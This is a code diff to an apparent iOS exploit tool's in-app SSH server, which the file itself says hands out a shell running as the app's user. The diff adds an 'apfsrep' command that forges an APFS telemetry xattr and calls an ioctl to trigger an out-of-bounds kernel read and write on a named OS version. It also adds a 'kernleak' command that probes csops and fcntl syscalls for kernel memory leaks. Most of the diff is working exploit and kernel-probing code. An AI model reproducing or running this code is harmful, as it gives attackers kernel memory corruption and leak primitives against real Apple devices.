@@ -1,3 +1,10 @@
+//
+// [INPUT]: receives operator commands over the in-app SSH channel and calls
+//          the existing probe and syscall helpers.
+// [OUTPUT]: exports the SSH server and its built-in diagnostic command set.
+// [POS]: owns the operator-facing control plane. Kernel-read/write probes are
+//        bounded diagnostics and do not claim a primitive from static evidence.
+//
 // SSHServer.swift — the stage-C tail of SPBY Helper: an in-app SSH server
 // that hands out a shell running with whatever uid the app process has.
 //
@@ -840,6 +847,7 @@ final class BuiltinShell: ShellLike {
         case "help": out = Self.helpText + "\n"
         case "helper": out = cmdHelper(args: Array(parts.dropFirst()))
         case "id": out = cmdID()
+        case "apfsrep": out = cmdApfsRep(args: Array(parts.dropFirst()))
         case "krwprep": out = cmdKRWPrep(args: Array(parts.dropFirst()))
         case "whoami": out = pwName(getuid()) + "\n"
         case "spawnprobe": out = cmdSpawnProbe(args: Array(parts.dropFirst()))
@@ -1075,6 +1083,7 @@ final class BuiltinShell: ShellLike {
         case "selftest": out = cmdSelfTest()
         case "sysctl": out = cmdSysctl(args: Array(parts.dropFirst()))
         case "ksysfuzz": out = cmdKSysFuzz(args: Array(parts.dropFirst()))
+        case "kernleak": out = cmdKernLeak(args: Array(parts.dropFirst()))
         case "csymfuzz": out = cmdCSymFuzz(args: Array(parts.dropFirst()))
         case "env":
             out = ProcessInfo.processInfo.environment
@@ -1104,6 +1113,72 @@ final class BuiltinShell: ShellLike {
         default:
             return "helper: start|status\n"
         }
+    }
+
+    /// apfsrep [reason] [subcmd] — drive the APFS `spec_telemetry` ioctl
+    /// (0xc0f84a7e) against a file in our own container after forging the
+    /// residency reason in the `com.apple.apfs.spec_telemetry` xattr.
+    ///
+    /// reason >= 7 lands outside the 7-slot per-reason arrays on 27.0.1 (OOB
+    /// read+write into the neighbouring record); 27.2.1 rejects it with EINVAL.
+    private func cmdApfsRep(args: [String]) -> String {
+        let reason = args.count > 0 ? (UInt16(args[0]) ?? 15) : 15
+        let sub = Int32(args.count > 1 ? (Int32(args[1]) ?? 2) : 2)
+        let name = "com.apple.apfs.spec_telemetry"
+        let path = NSHomeDirectory() + "/Documents/apfsrep.bin"
+
+        FileManager.default.createFile(atPath: path, contents: Data(repeating: 0, count: 4096))
+        let fd = open(path, O_RDWR)
+        guard fd >= 0 else { return "open failed errno=\(errno)\n" }
+        defer { close(fd) }
+
+        // record: byte0 bit0 set, byte2 bit6 + reason in bits 2..5
+        var rec = [UInt8](repeating: 0, count: 0x100)
+        rec[0] = 1
+        rec[2] = UInt8(0x40 | UInt8((reason & 0xf) << 2))
+        var setrc: Int32 = -1
+        var seterr: Int32 = 0
+        path.withCString { p in
+            name.withCString { n in
+                setrc = rec.withUnsafeBufferPointer { b in
+                    setxattr(p, n, b.baseAddress, b.count, 0, 0)
+                }
+                seterr = errno
+            }
+        }
+
+        var out = "file=\(path)\nreason=\(reason) sub=\(sub) setxattr=\(setrc) errno=\(seterr)\n"
+
+        // ioctl arg block: +0x18 holds a pointer to the selector word
+        var cmd = sub
+        var arg = [UInt8](repeating: 0, count: 0x40)
+        let rc: Int32 = withUnsafeMutablePointer(to: &cmd) { cp in
+            let base = UInt(bitPattern: cp)
+            for i in 0..<8 {
+                arg[0x18 + i] = UInt8(truncatingIfNeeded: base >> (8 * i))
+            }
+            return withUnsafeMutableBytes(of: &arg) { raw in
+                ioctl(fd, UInt(0xc0f84a7e), raw.baseAddress)
+            }
+        }
+        let ioerr = errno
+        out += "ioctl rc=\(rc) errno=\(ioerr)\n"
+
+        var back = [UInt8](repeating: 0, count: 0x100)
+        var grc: Int32 = -1
+        path.withCString { p in
+            name.withCString { n in
+                grc = back.withUnsafeMutableBufferPointer { b in
+                    getxattr(p, n, b.baseAddress, b.count, 0, 0)
+                }
+            }
+        }
+        out += "getxattr rc=\(grc)"
+        if grc > 0 {
+            out += " record[0..8]=" + back.prefix(8).map { String(format: "%02x", $0) }.joined()
+        }
+        out += "\n"
+        return out
     }
 
     private func cmdID() -> String {
@@ -12052,6 +12127,81 @@ final class BuiltinShell: ShellLike {
         """
 
     private var ksysfuzzJournal: String { docDir + "/ksysfuzz_journal.bin" }
+
+    // MARK: - kernleak — bounded syscall stack-copyout confirmation
+    //
+    // This command exercises only the exact user-facing shapes found in the
+    // 24A446 static audit. It records syscall return/errno and the returned
+    // bytes. It does not groom, crash, or attempt a write primitive.
+    private func cmdKernLeak(args: [String]) -> String {
+        let mode = args.first ?? "help"
+        let iterations = max(1, min(args.count > 1 ? (Int(args[1]) ?? 8) : 8, 128))
+
+        func hex(_ bytes: [UInt8]) -> String {
+            bytes.map { String(format: "%02x", $0) }.joined()
+        }
+
+        func runCSOps(_ op: UInt32, size: Int) -> [String] {
+            var lines = ["kernleak csops op=\(String(op, radix: 16)) size=\(size) iters=\(iterations)"]
+            for i in 0..<iterations {
+                var bytes = [UInt8](repeating: 0xa5, count: size)
+                var rc: Int32 = -1
+                var savedErrno: Int32 = 0
+                bytes.withUnsafeMutableBytes { raw in
+                    errno = 0
+                    rc = Darwin.csops(pid_t(getpid()), op, raw.baseAddress, UInt32(size))
+                    savedErrno = errno
+                }
+                lines.append(String(format: "  #%03d rc=%d errno=%d bytes=%@", i, rc, savedErrno, hex(bytes)))
+            }
+            return lines
+        }
+
+        func runFcntl() -> [String] {
+            let fPreallocate = 42 // F_PREALLOCATE; fstore_t is 32 bytes.
+            let fd = Darwin.open("/dev/null", O_RDONLY)
+            guard fd >= 0 else {
+                return [String(format: "kernleak fcntl open failed errno=%d", errno)]
+            }
+            defer { _ = Darwin.close(fd) }
+            var lines = ["kernleak fcntl F_PREALLOCATE(42) posmode=4 iters=\(iterations)"]
+            for i in 0..<iterations {
+                var bytes = [UInt8](repeating: 0xa5, count: 0x20)
+                bytes.withUnsafeMutableBytes { raw in
+                    raw.storeBytes(of: UInt32(4), toByteOffset: 0, as: UInt32.self)
+                    raw.storeBytes(of: Int32(4), toByteOffset: 4, as: Int32.self)
+                    raw.storeBytes(of: Int64(1), toByteOffset: 8, as: Int64.self)
+                    raw.storeBytes(of: Int64(0x1000), toByteOffset: 16, as: Int64.self)
+                }
+                var rc: Int32 = -1
+                var savedErrno: Int32 = 0
+                bytes.withUnsafeMutableBytes { raw in
+                    errno = 0
+                    rc = Darwin.fcntl(fd, fPreallocate, raw.baseAddress)
+                    savedErrno = errno
+                }
+                lines.append(String(format: "  #%03d rc=%d errno=%d bytes=%@", i, rc, savedErrno, hex(bytes)))
+            }
+            return lines
+        }
+
+        switch mode {
+        case "cs5":
+            return runCSOps(5, size: 0x14).joined(separator: "\n") + "\n"
+        case "cs6":
+            return runCSOps(6, size: 8).joined(separator: "\n") + "\n"
+        case "cs12", "cs18":
+            return runCSOps(0x12, size: 0x42).joined(separator: "\n") + "\n"
+        case "fcntl":
+            return runFcntl().joined(separator: "\n") + "\n"
+        case "all":
+            return (runCSOps(5, size: 0x14) + runCSOps(6, size: 8) +
+                    runCSOps(0x12, size: 0x42) + runFcntl())
+                .joined(separator: "\n") + "\n"
+        default:
+            return "kernleak cs5|cs6|cs12|fcntl|all [iterations]\n"
+        }
+    }
 
     private func cmdKSysFuzz(args: [String]) -> String {
         let sub = args.first ?? "help"
